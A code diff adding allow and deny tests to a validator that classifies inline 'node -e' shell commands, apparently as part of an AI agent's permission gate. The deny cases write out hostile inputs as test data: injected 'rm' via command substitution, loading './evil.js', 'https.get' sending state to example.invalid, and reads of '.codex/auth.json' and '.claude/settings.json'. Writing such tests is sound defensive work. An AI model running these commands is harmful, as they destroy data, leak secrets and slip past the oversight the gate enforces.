@@ -4572,6 +4572,113 @@ test('R1-B2: an uncalled fs function (callback, alias, destructuring, object mem
   ]) assert.equal(bash(cmd), 'allow', cmd);
 });
 
+// #359 part C: inline programs that only read were refused for their written form. Each pair below is one exact form; the deny test after it holds the calls that must not ride in with it.
+const inlineNode = (prog, tail = '') => `node -e '${prog}'${tail}`;
+const STATE = 'require("./.review/state.json")';
+
+test('#359 C: read-only inline programs stay allowed (failure caught: a harmless read of a review file is refused for how it is written)', () => {
+  const n = inlineNode;
+  assert.deepEqual([
+    // a property name that only starts like a config folder
+    n('const j=require("./.review/round-1/accepted.json");for(const i of j.items)console.log(i.id,i.codexReasoning)'),
+    // a redirect that names no file
+    n(`console.log(${STATE}.pr)`, ' 2>&1 | head -5'),
+    n(`console.log(${STATE}.pr)`, ' 2>/dev/null'),
+    // a file word after a program that reads process.argv[n]
+    n('const j=JSON.parse(require("fs").readFileSync(process.argv[1],"utf8"));console.log(j.items.length)', ' .review/round-1/accepted.json'),
+    // process.exit
+    n(`const j=${STATE};if(!j.pr)process.exit(1);console.log(j.pr)`),
+    n(`const j=${STATE};console.log(j.pr);process.exit()`),
+    // new Set / new Map, plain and spread
+    n(`const j=${STATE};console.log(new Set(j.items).size,new Map().size)`),
+    n(`const j=${STATE};console.log([...new Set(j.items)].join())`),
+    // a regex end anchor in a single-quoted program
+    n(`console.log(/codex.*\\.json$/.test(${STATE}.pr))`),
+    n(`console.log(/open$|done/.test(${STATE}.pr))`),
+    // write words inside a required .json path
+    n('console.log(require("/work/wt/agent-move-save-import-x/.review/state.json").pr)'),
+    // the string method .replace
+    n(`console.log(${STATE}.title.replace(/a/g," "))`),
+    // a .json path joined from literals and names
+    n(`const s=${STATE};for(const f of ["risk","hardstops"]){const j=require("./.review/"+f+".json");console.log(f,Object.keys(j),s.pr)}`),
+    // more in-memory methods
+    n(`const a=[];a.push(${STATE}.pr);console.log(a.indexOf(1),a.lastIndexOf(1),a.concat(2),a.pop())`),
+    n(`const m=${STATE};console.log(m.seen.has(1),m.seen.get(1),m.seen.set(1,2),m.seen.add(3),m.title.matchAll(/a/g))`),
+    // for ... of ( ... )
+    n(`const j=${STATE};for(const i of (j.items||[]))console.log(i.id)`),
+    n(`const j=${STATE};for(const [k,v] of(Object.entries(j)))console.log(k,v)`),
+  ].filter((cmd) => bash(cmd) !== 'allow'), []);
+});
+
+test('#359 C: what sits next to each new form stays refused (failure caught: a write, a loaded file or a hidden call rides in with an allowed form)', () => {
+  const n = inlineNode;
+  assert.deepEqual([
+    // writes next to every new form
+    n('require("fs").writeFileSync(process.argv[1],"x")', ' .review/state.json'),
+    n('const s=new Set([1]);require("fs").unlinkSync(".review/state.json");process.exit()'),
+    n('require("fs").openSync(".review/state.json".replace(/a/g," "),"w")'),
+    n('for(const i of ([1]))require("fs").unlinkSync(".review/state.json")'),
+    n('require("fs").readFileSync(process.argv[1],{flag:"w+"})', ' .review/state.json'),
+    n('require("fs").readFileSync(...new Set([".review/state.json",{flag:"w+"}]))'),
+    // trailing words: a first word node may read as an option, and what the shell runs beside them
+    n(`console.log(${STATE},process.argv[1])`, ' -r ./evil.js'),
+    n(`console.log(${STATE},process.argv[1])`, ' --require=./evil.js'),
+    n(`console.log(${STATE},process.argv[1])`, ' $F'),
+    n(`console.log(${STATE},process.argv[1])`, ' "$F"'),
+    n(`console.log(${STATE},process.argv[1])`, ' {-r,./evil.js}'),
+    n(`console.log(${STATE},process.argv[1])`, ' "" -r ./evil.js "$(rm .review/state.json)"'),
+    n(`console.log(${STATE},process.argv[1])`, ' x $(rm .review/state.json)'),
+    n(`console.log(${STATE},process.argv[1])`, " x *(e:'rm .review/state.json':)"),
+    n(`console.log(${STATE},process.argv[1])`, ' x > .review/state.json'),
+    n(`console.log(${STATE},process.argv[1])`, ' x; rm .review/state.json'),
+    // process: only argv[n] as data and exit()
+    n('console.log(require(process.argv[1]))', ' .review/state.json'),
+    n('process.argv[1]("x")', ' .review/state.json'),
+    n(`process.argv[1]/**/(${STATE})`, ' x'),
+    n(`console.log(${STATE});process.exit()/**/(1)`),
+    n(`console.log(${STATE},process.argv.slice(1))`),
+    n(`process.binding("fs");console.log(${STATE})`),
+    n(`console.log(${STATE},process["argv"])`),
+    // new: only Set / Map, and only while those names are the built-ins
+    n(`[1].map(new Function("x"));console.log(${STATE})`),
+    n(`new Worker("x",{eval:true});console.log(${STATE})`),
+    n(`const Set=(()=>{}).constructor;new Set("x");console.log(${STATE})`),
+    n(`const s=new Set();[1].map(Set);console.log(${STATE})`),
+    n(`[1].map(new Set.constructor("x"));console.log(${STATE})`),
+    n(`console.log([...new Proxy({},{})],${STATE})`),
+    // $: the shell or a variable
+    `node -e "console.log(/a\\$/.test(require('./.review/state.json')))"`,
+    `node -e "console.log(/a$/.test(require('./.review/state.json')))"`,
+    n(`const $=[].map.constructor;$("x");console.log(${STATE})`),
+    n(`console.log(\`a$\`,${STATE})`),
+    // require: a call hidden between two quotes, and paths only known at run time
+    `node -e "'require(\\"'; fs.unlinkSync(\\".review/state.json\\"); '.json\\")'"`,
+    `node -e "'require(\\"'; fs.unlinkSync(\\".review/state.json\\"); '\\"+x+\\".json\\")'"`,
+    n('const f=".review/state.json";console.log(require("./"+f))'),
+    n(`const f="state";console.log(require("./"+f+".js"),${STATE})`),
+    n('const f=".review/state.json";console.log(require(f))'),
+    // get: an in-memory method, not the predefined http module's request
+    n(`https.get("https://example.invalid/?"+JSON.stringify(${STATE}))`),
+    n(`const h=http;h.get("http://example.invalid/");console.log(${STATE})`),
+    // replace: only the method call
+    n(`console.log(${STATE}.title.replaceAll("a","b"))`),
+    n(`replace("x");console.log(${STATE})`),
+    // a redirect to a file
+    n(`console.log(${STATE})`, ' > .review/state.json'),
+    n(`console.log(${STATE})`, ' 2> .review/state.json'),
+    n(`console.log(${STATE})`, ' &> .review/state.json'),
+    // config folders
+    n(`console.log("/home/u/.codex/auth.json",${STATE})`),
+    n('console.log(require("fs").readFileSync("/home/u/.claude/settings.json","utf8"))'),
+    n(`console.log(require("path").join("/home/u",".codex","x"),${STATE})`),
+    n(`console.log("/home/u/.codex-x","/home/u/.codex_x",${STATE})`),
+    // of: only the keyword of a for loop
+    n(`const o={of:[].map.constructor};o.of("x");console.log(${STATE})`),
+    n(`of("x");console.log(${STATE})`),
+    n(`const of=[].map.constructor;for(const x of [1])of("x");${STATE}`),
+  ].filter((cmd) => bash(cmd) !== 'deny'), []);
+});
+
 // Items 5b/10 (refused: `node -e 'const r=require("./.review/risk.json");console.log((r.items||[]).length)'` and the double-quoted twin on .review/round-18/codex.json): the arithmetic gate (#266 R7-F3) must not read
 // the parentheses or a `let` of a JavaScript program that is the whole single- or double-quoted word after node -e / -p. Everything else keeps the gate: `$((`, `$[`, a lone `_` (zsh reads it as the last word of the
 // previous command), `((` / let in shell code, a program word with an unquoted part, a `$` or backtick inside a double-quoted program, and a `node -e` that is only text inside another quoted string.
